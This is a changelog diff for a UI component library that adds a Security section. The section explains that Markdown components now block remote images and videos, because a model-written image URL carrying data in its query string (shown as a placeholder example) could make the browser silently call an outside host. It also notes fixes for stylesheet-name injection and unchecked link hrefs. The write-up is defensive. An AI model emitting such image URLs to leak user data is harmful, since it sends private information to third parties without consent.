@@ -13,6 +13,11 @@ item (see `ROADMAP.md`, Week 4).
 
 ## [Unreleased]
 
+### Security
+
+- `Markdown` and `StreamingMarkdown` load images only from the app's own site by default: a path without a query. An image on another site becomes a link with its alt text, and a video or YouTube URL never plays. Before, `![](https://any-host/a.mp4?d=…)` in text a model was talked into writing made the browser call that host with no click. Pass `allowImage` to allow the hosts you trust; an app that shows remote images in Markdown needs it.
+- `StyleScope` and `ThemeInit` check the names they write into their stylesheet (font roles, scale steps) as they already checked the values, so a stored config cannot close the rule. `Logo` and `Kbar` pass `href` through the same check as every other link.
+
 ### Added
 
 - `AccordionGroup` takes `variant`: `"split"` (the new default) is one joined panel whose open row slides apart from the rest, `"cards"` gives every row its own card and lifts the open one, `"lines"` has no box, only hairlines, and `"outline"` is the look it had before.
